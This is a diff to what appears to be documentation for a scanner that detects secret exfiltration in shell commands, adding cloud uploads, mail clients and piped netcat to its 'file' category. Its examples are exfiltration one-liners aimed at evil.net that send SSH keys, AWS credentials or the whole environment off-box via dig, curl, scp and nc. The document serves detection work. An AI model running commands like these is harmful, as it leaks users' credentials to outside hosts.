@@ -55,7 +55,9 @@ is *both* an outbound call *and* carries a secret-shaped value is reported as
 - `dns` — a secret smuggled into a DNS query name (`dig $PRIVATE_KEY.evil.net`)
 - `file` — a credential file piped to a sink (`cat ~/.ssh/id_rsa | curl …`),
   or a file a secret was staged into and then sent off-box with `scp` / `rsync`
-  / `sftp` to a remote target (`scp /tmp/k.txt user@evil.net:/loot/`),
+  / `sftp` to a remote target (`scp /tmp/k.txt user@evil.net:/loot/`), a cloud
+  upload (`aws s3 cp`, `gsutil cp`, `rclone copy`, `gh gist create`), a mail
+  client (`mail … < file`), or a reader piped onward (`tar czf - /tmp/k | nc …`),
   covering SSH keys, `~/.aws/credentials`, `.netrc`, `.env`, and keystores
 - `env-dump` — the whole environment shipped off-box (`printenv | curl …`)
 - `near-network` — a secret on an outbound line (raw socket, netcat, websocket)
